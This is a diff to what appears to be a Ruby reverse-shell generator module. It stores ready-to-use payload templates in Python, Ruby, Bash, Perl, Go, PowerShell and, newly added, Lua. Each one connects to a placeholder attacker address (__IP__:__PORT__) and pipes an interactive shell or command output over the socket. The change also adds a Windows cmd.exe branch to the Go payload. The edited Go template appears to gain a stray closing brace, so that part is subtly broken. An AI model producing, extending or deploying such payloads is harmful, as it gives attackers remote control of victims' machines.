@@ -69,7 +69,7 @@ finally:
         s.close()
     except OSError:
         pass
-  PY
+PY
 
   RUBY = <<~RB
 #!/usr/bin/env ruby
@@ -116,23 +116,32 @@ exec 5<>/dev/tcp/__IP__/__PORT__ && /bin/bash -i <&5 >&5 2>&5
 package main
 
 import (
-  "net"
-  "os/exec"
+	"net"
+	"os/exec"
+	"runtime"
 )
-
 func main() {
-  c, err := net.Dial("tcp", "__IP__:__PORT__")
-  if err != nil {
-  return }
-defer c.Close()
+	c, err := net.Dial("tcp", "__IP__:__PORT__")
+	if err != nil {
+		return
+	}
+	defer c.Close()
 
-cmd := exec.Command("sh")
-cmd.Stdin = c
-cmd.Stdout = c
-cmd.Stderr = c
-_ = cmd.Run()
+	shell := "/bin/sh"
+	args := []string{"-i"}
+	if runtime.GOOS == "windows" {
+		shell = "cmd.exe"
+		args = []string{"/Q", "/K"}
+	}
+
+	cmd := exec.Command(shell, args...)
+	cmd.Stdin = c
+	cmd.Stdout = c
+	cmd.Stderr = c
+	_ = cmd.Run()
 }
-  GO
+}
+GO
 
   PERL = <<~PL
 #!/usr/bin/env perl
@@ -177,19 +186,45 @@ while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0) {
     $stream.Flush();
 }
 $client.Close();
-  PWS
+PWS
+
+  LUA = <<~LUA_
+local host, port = "__IP__", __PORT__
+local socket = require("socket")
+
+local tcp = assert(socket.tcp())
+assert(tcp:connect(host, port))
+
+while true do
+  local cmd, status = tcp:receive("*l")
+  if status == "closed" or not cmd then
+    break
+  end
+
+  if cmd ~= "" then
+    local f = io.popen(cmd, "r")
+    if f then
+      local out = f:read("*a") or ""
+      f:close()
+      tcp:send(out)
+    end
+  end
+end
+
+tcp:close()
+LUA_
 
   ITEMS = {
     python:     { ext: ".py",  content: PYTHON },
-    ruby:       { ext: ".rb",  content: RUBY },
-    bash:       { ext: ".sh",  content: BASH },
-    perl:       { ext: ".pl",  content: PERL },
-    golang:     { ext: ".go",  content: GO },
-    lua:        { ext: ".lua", content: "" },
-    powershell: { ext: ".ps1", content: PWS}
-  }.freeze
+    ruby:       { ext: ".rb",  content: RUBY   },
+    bash:       { ext: ".sh",  content: BASH   },
+    perl:       { ext: ".pl",  content: PERL   },
+    golang:     { ext: ".go",  content: GO     },
+    lua:        { ext: ".lua", content: LUA    },
+    powershell: { ext: ".ps1", content: PWS    } 
+  }
 
   def self.fetch(platform)
     ITEMS.fetch(platform.to_sym)
   end
-end
+end 
